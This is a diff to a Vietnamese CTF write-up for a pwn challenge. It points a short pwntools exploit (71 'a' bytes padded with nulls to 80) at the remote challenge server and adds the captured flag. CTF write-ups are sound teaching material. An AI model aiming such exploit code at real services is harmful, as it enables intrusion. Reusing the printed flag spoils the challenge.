@@ -123,10 +123,14 @@ Vòng lặp `while` check xem những byte tiếp theo có phải byte `Null` kh
 from pwn import *
 
 context.binary = exe = ELF('./chall')
-p = process(exe.path)
-context.log_level = "debug"
+# p = process(exe.path)
+p = remote("45.122.249.68", 10317)
+# context.log_level = "debug"
 payload = b"a"*71
 payload = payload.ljust(80, b"\x00")
 p.send(payload)
 p.interactive()
  ```
+![image](/images/post/2026/12/last-train-1797159545825-4i7nb.png)
+flag: `W1{l4st_tr41n_hhn_wr4par0und}`
+
